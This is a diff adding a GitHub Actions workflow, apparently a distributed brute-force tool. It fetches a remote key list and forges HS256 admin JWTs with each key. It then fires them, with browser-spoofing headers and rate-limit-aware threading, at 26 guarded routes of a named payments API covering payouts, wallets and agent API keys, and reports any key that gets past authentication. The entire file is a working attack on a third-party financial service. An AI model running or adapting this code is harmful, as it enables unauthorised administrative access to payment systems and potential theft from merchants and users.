@@ -1,0 +1,192 @@
+name: access-oracle
+on:
+  workflow_dispatch:
+    inputs:
+      shape:
+        description: shape
+        required: false
+        default: 'A'
+      start:
+        description: start
+        required: false
+        default: '0'
+      count:
+        description: count
+        required: false
+        default: '26'
+      tag:
+        description: tag
+        required: false
+        default: 'job'
+      src:
+        description: src
+        required: false
+        default: 'https://raw.githubusercontent.com/dateng2024/endpoint-heartbeat/main/keys.txt'
+      start_at:
+        description: barrier epoch
+        required: false
+        default: '0'
+permissions:
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 10
+    steps:
+      - name: fire
+        env:
+          SHAPE: ${{ inputs.shape }}
+          START: ${{ inputs.start }}
+          COUNT: ${{ inputs.count }}
+          TAG: ${{ inputs.tag }}
+          SRC: ${{ inputs.src }}
+          START_AT: ${{ inputs.start_at }}
+          THREADS: '20'
+        run: |
+          set -u
+          IP4=$(curl -s -m 15 https://api.ipify.org || true)
+          echo "TAG=${TAG}"
+          echo "IP4=${IP4}"
+          echo "BOOT_EPOCH=$(date +%s.%N)"
+          if [ "${START_AT}" != "0" ] && [ -n "${START_AT}" ]; then
+            python3 -c 'import sys,time; d=float(sys.argv[1])-time.time(); time.sleep(d) if d>0 else None' "${START_AT}"
+          fi
+          echo "FIRE_EPOCH=$(date +%s.%N)"
+          curl -sS -m 120 "$SRC" | sed -n "$((START+1)),$((START+COUNT))p" > /tmp/keys.txt
+          echo "KEYS=$(wc -l < /tmp/keys.txt)"
+          python3 - <<'PY'
+          #!/usr/bin/env python3
+          """R20 runner: HS256 access-token online oracle over 26 guarded GET routes (per-route 100/60s bucket).
+          Reads candidate keys from /tmp/keys.txt (one per line), env START/SHAPE/THREADS.
+          Emits SUMMARY / ROUTE / HIT / RETRY lines (non-401 or 401-with-Set-Cookie/different-body = HIT)."""
+          import os, sys, json, hmac, hashlib, base64, time, http.client, ssl, statistics, threading
+          from concurrent.futures import ThreadPoolExecutor
+
+          UA = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+          HOST = "api.pgspay.com"
+          ROUTES = ["dashboard/summary","merchant","merchant/me/chains","merchant/1","payout/requests",
+                    "settlement/addresses","settlement/1/addresses","transaction/incoming","transaction/settlement",
+                    "wallet/deposit-wallets","wallet/deposit-wallets/summary","wallet/deposit-wallets/1/balance",
+                    "wallet/mapped-user","agent","agent/1","agent/me","agent/me/api-key",
+                    "dashboard/admin/payout-wallet-status","dashboard/platform/energy-revenue",
+                    "dashboard/platform/energy-transactions","admin-config/energy-rates",
+                    "dashboard/merchant/payout-wallet","platform/members","my/members","payment-requests","merchant/me"]
+          BASE401 = b'{"message":"Unauthorized","statusCode":401}'
+          START = int(os.environ.get("START", "0"))
+          SHAPE = os.environ.get("SHAPE", "A")
+          THREADS = int(os.environ.get("THREADS", "20"))
+          TIMEOUT = float(os.environ.get("TIMEOUT", "25"))
+          keys = [l.rstrip("\n").rstrip("\r") for l in open("/tmp/keys.txt", errors="replace") if l.rstrip("\n").rstrip("\r")]
+          N = len(keys)
+          now = int(time.time())
+
+          def b64u(b):
+              return base64.urlsafe_b64encode(b).rstrip(b"=").decode()
+
+          hb = b64u(b'{"alg":"HS256","typ":"JWT"}')
+          SHAPES = {
+              "A": {"sub":1,"id":1,"userId":1,"uid":1,"username":"admin","email":"admin@pgspay.com","userRole":"PLATFORM",
+                    "role":"PLATFORM","memberships":[{"entityType":"PLATFORM","role":"ADMIN","entityId":1}],
+                    "type":"access","tokenType":"access","isReadOnly":False,"iat":now-60,"exp":now+86400},
+              "S1": {"sub":1,"username":"admin","iat":now-60,"exp":now+86400},
+              "S3": {"sub":1,"iat":now-60,"exp":now+86400},
+              "C": {"sub":"1","id":"1","userId":"1","uid":"1","username":"admin","userRole":"PLATFORM","role":"PLATFORM",
+                    "type":"access","iat":now-60,"exp":now+86400},
+              "S2": {"userId":1,"username":"admin","userRole":"PLATFORM","iat":now-60,"exp":now+86400},
+          }
+          pb = b64u(json.dumps(SHAPES[SHAPE], separators=(",", ":")).encode())
+          msg = (hb + "." + pb).encode()
+
+          def make_tok(k):
+              sig = b64u(hmac.new(k.encode("utf-8"), msg, hashlib.sha256).digest())
+              return hb + "." + pb + "." + sig
+
+          tls = threading.local()
+          lock = threading.Lock()
+          hits = []
+          retries = []
+          per = {r: {"n": 0, "s401": 0, "s429": 0, "s0": 0, "s5": 0, "rem_min": None} for r in ROUTES}
+          cnt = {"ok": 0, "r429": 0, "err": 0, "s5": 0}
+          lat = []
+
+          def _conn(fresh=False):
+              c = getattr(tls, "c", None)
+              if fresh or c is None:
+                  if c is not None:
+                      try: c.close()
+                      except Exception: pass
+                  c = http.client.HTTPSConnection(HOST, 443, timeout=TIMEOUT, context=ssl.create_default_context())
+                  tls.c = c
+              return c
+
+          def one(i):
+              route = ROUTES[i % len(ROUTES)]
+              key = keys[i]
+              tok = make_tok(key)
+              hdr = {"User-Agent": UA, "Accept": "application/json, text/plain, */*", "Accept-Language": "en-US,en;q=0.9",
+                     "Origin": "https://dashboard.pgspay.com", "Referer": "https://dashboard.pgspay.com/",
+                     "X-CSRF-Token": "1", "Cookie": "__Host-access_token=" + tok}
+              st, h, body = 0, {}, b""
+              t0 = time.time()
+              for attempt in range(2):
+                  try:
+                      c = _conn(attempt > 0)
+                      c.request("GET", "/" + route, headers=hdr)
+                      r = c.getresponse()
+                      body = r.read()
+                      st = r.status
+                      h = {k.lower(): v for k, v in r.getheaders()}
+                      if r.will_close:
+                          try: c.close()
+                          except Exception: pass
+                          tls.c = None
+                      break
+                  except Exception:
+                      st = 0
+                      try:
+                          if getattr(tls, "c", None): tls.c.close()
+                      except Exception: pass
+                      tls.c = None
+              ms = int((time.time() - t0) * 1000)
+              rem = h.get("x-ratelimit-remaining", "")
+              sc = h.get("set-cookie", "")
+              with lock:
+                  lat.append(ms)
+                  pr = per[route]
+                  pr["n"] += 1
+                  if rem.isdigit():
+                      v = int(rem)
+                      pr["rem_min"] = v if pr["rem_min"] is None else min(pr["rem_min"], v)
+                  if st == 0:
+                      cnt["err"] += 1; pr["s0"] += 1; retries.append(i)
+                  elif st == 429:
+                      cnt["r429"] += 1; pr["s429"] += 1; retries.append(i)
+                  elif st >= 500:
+                      cnt["s5"] += 1; pr["s5"] += 1; retries.append(i)
+                  elif st == 401 and not sc and body.strip() == BASE401:
+                      cnt["ok"] += 1; pr["s401"] += 1
+                  else:
+                      hits.append({"i": i, "idx": START + i, "route": route, "st": st, "sc": sc[:200],
+                                   "len": h.get("content-length", ""), "body": body[:300].decode("utf-8", "replace"),
+                                   "key_b64": base64.b64encode(key.encode("utf-8")).decode(), "raw_key": key})
+
+          t_start = time.time()
+          with ThreadPoolExecutor(max_workers=THREADS) as ex:
+              list(ex.map(one, range(N)))
+          t_end = time.time()
+
+          print("SUMMARY start=%d n=%d shape=%s ok=%d hit=%d r429=%d err=%d s5=%d ms_p50=%s ms_max=%s dur=%.1f threads=%d" % (
+              START, N, SHAPE, cnt["ok"], len(hits), cnt["r429"], cnt["err"], cnt["s5"],
+              int(statistics.median(lat)) if lat else 0, max(lat) if lat else 0, t_end - t_start, THREADS))
+          for r in ROUTES:
+              p = per[r]
+              if p["n"]:
+                  print("ROUTE %s n=%d s401=%d s429=%d s0=%d s5=%d rem_min=%s" % (
+                      r, p["n"], p["s401"], p["s429"], p["s0"], p["s5"], p["rem_min"]))
+          for x in hits:
+              print("HIT idx=%(idx)d route=%(route)s st=%(st)d sc=%(sc)s len=%(len)s key_b64=%(key_b64)s body=%(body)s" % x)
+              print("HITKEY idx=%(idx)d key=%(raw_key)s" % x)
+          for i in retries:
+              print("RETRY %d" % (START + i))
+          PY
+          echo "DONE_EPOCH=$(date +%s.%N)"
